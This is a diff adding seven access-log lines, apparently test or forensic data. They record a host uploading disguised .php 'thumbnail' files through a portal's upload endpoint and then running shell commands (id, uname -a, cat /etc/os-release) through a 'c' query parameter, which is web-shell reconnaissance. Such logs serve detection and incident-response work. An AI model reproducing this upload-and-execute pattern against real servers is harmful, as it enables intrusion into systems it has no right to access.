@@ -1,0 +1,7 @@
+10.0.0.5 - - [02/Dec/2026:03:09:00 +0000] "GET /portal/api/status HTTP/1.1" 200 40 "-" "curl/8.5.0"
+10.0.0.5 - - [02/Dec/2026:03:09:30 +0000] "POST /portal/media/upload.php HTTP/1.1" 200 51 "-" "curl/8.5.0"
+10.0.0.5 - - [02/Dec/2026:03:09:33 +0000] "GET /portal/media/files/thumb_7f3a.php?c=id HTTP/1.1" 200 54 "-" "curl/8.5.0"
+10.0.0.5 - - [02/Dec/2026:03:11:02 +0000] "POST /portal/media/upload.php HTTP/1.1" 200 51 "-" "curl/8.5.0"
+10.0.0.5 - - [02/Dec/2026:03:11:05 +0000] "GET /portal/media/files/thumb_91c2.php?c=uname+-a HTTP/1.1" 200 54 "-" "curl/8.5.0"
+10.0.0.5 - - [02/Dec/2026:03:13:40 +0000] "POST /portal/media/upload.php HTTP/1.1" 200 51 "-" "curl/8.5.0"
+10.0.0.5 - - [02/Dec/2026:03:13:44 +0000] "GET /portal/media/files/thumb_c0de.php?c=cat+/etc/os-release HTTP/1.1" 200 54 "-" "curl/8.5.0"
